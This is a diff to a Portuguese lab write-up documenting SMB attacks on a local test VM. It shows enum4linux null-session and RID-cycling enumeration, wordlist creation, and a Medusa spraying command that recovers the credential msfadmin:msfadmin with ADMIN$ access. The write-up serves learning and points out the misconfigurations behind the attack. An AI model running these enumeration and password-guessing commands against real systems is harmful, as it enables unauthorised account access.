@@ -200,29 +200,97 @@ A credencial padrão `admin:password` foi validada manualmente como funcional no
 
 ## 💥 Cenário 3: Password spraying em SMB com enumeração de usuários
 
-*(em andamento)*
+### Enumeração via enum4linux
 
-<!--
-Estrutura sugerida para preencher:
+O primeiro passo foi enumerar informações do serviço SMB sem nenhuma credencial, utilizando o `enum4linux`:
 
-### Enumeração de usuários
 ```bash
-enum4linux 192.168.56.102
-```
-ou
-```bash
-smbclient -L //192.168.56.102/ -N
+enum4linux -a 192.168.56.102 | tee enum4_output.txt
 ```
 
-![Enumeração de usuários via SMB](images/09-smb-enumeracao-usuarios.png)
+![Enumeração inicial via enum4linux](images/09-enum4linux-enumeracao-smb.png)
 
-### Password spraying
-```bash
-medusa -h 192.168.56.102 -U users_smb.txt -p senha_unica -M smbnt
+Essa primeira etapa já revelou uma vulnerabilidade importante: o servidor **permite sessão nula (null session)**, ou seja, é possível se conectar via SMB sem fornecer usuário ou senha:
+
+```
+[+] Server 192.168.56.102 allows sessions using username '', password ''
 ```
 
-![Resultado do password spraying em SMB](images/10-smb-password-spraying.png)
--->
+### Enumeração de usuários (RID cycling)
+
+Com a sessão nula habilitada, o `enum4linux` conseguiu listar **todos os usuários do sistema** através da técnica de RID cycling (consulta incremental de identificadores de conta):
+
+![Lista de usuários enumerados via SMB](images/10-enum4linux-usuarios-smb.png)
+
+Entre os usuários identificados, destacam-se: `msfadmin`, `root`, `service`, `user`, `postgres`, `mysql`, `proftpd`, `ftp`, `sync`. O usuário `msfadmin` já era conhecido do cenário de FTP, o que motivou testar o reaproveitamento da mesma credencial neste serviço.
+
+### Enumeração de compartilhamentos
+
+A mesma varredura também listou os compartilhamentos (shares) disponíveis no servidor:
+
+![Compartilhamentos SMB enumerados](images/11-enum4linux-compartilhamentos-smb.png)
+
+```
+Sharename   Type   Comment
+---------   ----   -------
+tmp         Disk   oh noes!
+```
+
+O compartilhamento `tmp` permitiu listagem (`Listing: OK`) **sem autenticação**, com o próprio comentário do sistema ("oh noes!") sinalizando se tratar de uma configuração insegura — outra evidência de má configuração do ambiente.
+
+### Criação das wordlists
+
+A partir dos usuários enumerados, foram criadas wordlists específicas para o ataque de password spraying:
+
+![Criação das wordlists de usuários e senhas](images/12-criacao-wordlists-smb.png)
+
+```bash
+echo -e "user\nmsfadmin\nservice" > smb_users.txt
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+```
+
+**Usuários (`smb_users.txt`):**
+```
+user
+msfadmin
+service
+```
+
+**Senhas (`senhas_spray.txt`):**
+```
+password
+123456
+Welcome123
+msfadmin
+```
+
+> 📌 **Nota conceitual:** o comando executado a seguir combina todos os usuários com todas as senhas (3 × 4 = 12 tentativas), o que tecnicamente se aproxima mais de um brute force cruzado. Um password spraying "puro" testaria **uma única senha fixa contra vários usuários** (flag `-p` em minúsculo no Medusa), abordagem usada para evitar bloqueios de conta por excesso de tentativas em um mesmo login.
+
+### Execução do password spraying
+
+```bash
+medusa -h 192.168.56.102 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
+```
+
+**Parâmetros utilizados:**
+- `-M smbnt` → módulo de autenticação SMB/NTLM
+- `-t 2` → threads simultâneas por host
+- `-T 50` → hosts simultâneos (sem efeito prático aqui, já que há apenas um alvo)
+
+![Resultado do password spraying em SMB](images/13-medusa-smb-password-spraying.png)
+
+O Medusa encontrou uma credencial válida:
+
+```
+ACCOUNT FOUND: [smbnt] Host: 192.168.56.102
+User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+```
+
+### Conclusão do cenário
+
+A credencial `msfadmin:msfadmin` — a mesma já identificada no cenário de FTP — também é válida para o serviço SMB, com acesso confirmado ao compartilhamento administrativo `ADMIN$`. Isso evidencia um risco adicional: **reutilização de senha entre serviços diferentes**, que permite que o comprometimento de uma única credencial dê acesso a múltiplos pontos do sistema. Combinado à sessão nula habilitada e ao compartilhamento `tmp` acessível sem autenticação, o ambiente apresentou múltiplas falhas de configuração exploráveis em cadeia.
+
+📄 [Ver saída completa da enumeração](scripts/enum4_output.txt)
 
 ---
 
@@ -271,7 +339,15 @@ medusa-bruteforce-lab/
 │   ├── 05-dvwa-login-form-source.png
 │   ├── 06-medusa-dvwa-sessao-nao-autenticada.png
 │   ├── 07-curl-validacao-acesso-dvwa.png
-│   └── 08-curl-comparacao-sucesso-falha.png
+│   ├── 08-curl-comparacao-sucesso-falha.png
+│   ├── 09-enum4linux-enumeracao-smb.png
+│   ├── 10-enum4linux-usuarios-smb.png
+│   ├── 11-enum4linux-compartilhamentos-smb.png
+│   ├── 12-criacao-wordlists-smb.png
+│   └── 13-medusa-smb-password-spraying.png
 └── scripts/
-    └── scan-nmap.txt
+    ├── scan-nmap.txt
+    ├── enum4_output.txt
+    ├── smb_users.txt
+    └── senhas_spray.txt
 ```
